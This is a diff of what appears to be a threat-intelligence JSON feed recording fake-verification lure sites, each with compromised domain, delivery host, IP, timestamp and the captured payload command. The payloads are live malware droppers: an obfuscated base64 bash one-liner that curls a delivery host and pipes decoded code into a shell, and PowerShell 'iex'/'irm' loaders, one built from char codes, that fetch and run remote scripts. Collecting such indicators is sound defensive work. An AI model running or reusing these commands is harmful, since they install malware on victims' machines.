@@ -1,5 +1,25 @@
 [
   {
+    "UrlDomain": "zee.ph",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "77.37.83.97"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29945228",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_391b=e6ade7;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9mZTk4MjU2ZWZhMzhiYjE0MGU4OTRmMzQ2NzQzZDVkNzUyZGJlYzZiMTQ4YThkMTg3MDA1ZjlkYTU5ODg2NTkwJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxed1c1h055q0omll511xmk2",
+    "ScannedAt": "2026-12-08T07:10:50.754000+00:00"
+  },
+  {
     "UrlDomain": "evergreenhomes.in",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -7592,40 +7612,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmx4fjbrb000l0omlx32d22u8",
     "ScannedAt": "2026-12-01T08:23:07.533000+00:00"
-  },
-  {
-    "UrlDomain": "danielnixon.co.uk",
-    "DeliveryUrl": [
-      "apyo.org"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "159.65.28.10"
-    ],
-    "Related": [],
-    "Payload": "powershell \"for(){$vach={&($($rqzk='';(0x69, 0x65, 0x78)|%{$rqzk=$rqzk+[char]$_};$rqzk)) $($u='https://' + 'apyo[.]org/k0Wh'; & {&($($rvmc='';(0x69, 0x72, 0x6d)|%{$rvmc=$rvmc+[char]$_};$rvmc)) $u})}; $x={& $vach}; & $x;break}\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx4dhv9e0g7q0omlakefaou1",
-    "ScannedAt": "2026-12-01T07:26:00.392000+00:00"
-  },
-  {
-    "UrlDomain": "papatty.ir",
-    "DeliveryUrl": [
-      "script.google.com",
-      "codes-veri.beer",
-      "softify.lat"
-    ],
-    "PayloadUrl": [
-      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
-      "https://softify.lat/w/8ecec3ba"
-    ],
-    "IP": [
-      "171.22.25.49"
-    ],
-    "Related": [],
-    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx4cmw0z0g5h0oml1lsv1muw",
-    "ScannedAt": "2026-12-01T07:01:55.040000+00:00"
   }
 ]
